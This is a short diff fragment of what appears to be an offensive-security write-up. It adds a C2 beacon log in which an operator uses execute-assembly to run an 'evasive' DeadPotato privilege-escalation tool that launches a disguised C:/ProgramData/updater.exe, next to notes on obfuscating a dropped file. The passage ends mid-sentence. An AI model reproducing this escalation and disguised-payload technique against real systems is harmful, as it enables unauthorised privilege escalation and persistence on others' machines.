@@ -431,7 +431,13 @@ I could try to use the built in potato BOFs in adaptix but i have not had a good
 
 The other option is to drop the file on disk and execute it on disk, which would require some obfuscation and an upload
 
+```python
+[27/12 19:54:20] ethan [60939333] beacon > execute-assembly ~/hsm/evasive/DeadPotato.exe -exe C:/ProgramData/updater.exe
+[27/12 19:54:20] [*] Task: execute .NET assembly
+[27/12 19:54:21] [*] Agent called server, sent [2.27 Mb]
+```
 
+So ill use `execute-assembly` to 
 
 
 
